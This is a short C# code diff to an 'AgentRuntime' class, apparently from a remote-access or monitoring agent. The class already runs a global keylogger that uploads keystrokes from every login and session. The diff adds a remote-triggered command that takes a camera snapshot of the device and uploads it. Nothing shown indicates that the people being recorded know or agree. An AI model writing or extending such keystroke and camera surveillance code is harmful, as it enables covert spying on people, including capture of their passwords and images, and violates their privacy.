@@ -46,6 +46,7 @@ public sealed class AgentRuntime
     private HubConnection? _hub;
     private AgentMediaBridge? _media;
     private Keylogger? _keylogger;
+    private CameraCapture? _camera;
     private Guid? _activeSessionId;
     private bool _revoked;
 
@@ -93,6 +94,7 @@ public sealed class AgentRuntime
             // Global keystroke capture (every login, every session) + activity heartbeat.
             _keylogger = new Keylogger(UploadKeystrokesAsync, _log);
             _keylogger.Start();
+            _camera = new CameraCapture(_http, () => _config.DeviceId, () => _accessToken, _log);
             _ = Task.Run(() => ActivityLoopAsync(_cts.Token));
 
             var backoff = MinBackoff;
@@ -336,6 +338,13 @@ public sealed class AgentRuntime
         {
             _media?.HandleRemoteInput(input);
             return Task.CompletedTask;
+        });
+
+        hub.On<CameraSnapshotRequestDto>("TakeCameraSnapshot", async request =>
+        {
+            _log.Info($"Camera snapshot requested for device {request.DeviceId}.");
+            if (_camera is not null)
+                await _camera.CaptureAndUploadAsync();
         });
 
         hub.On<SessionTerminationDto>("SessionRevoked", async termination =>
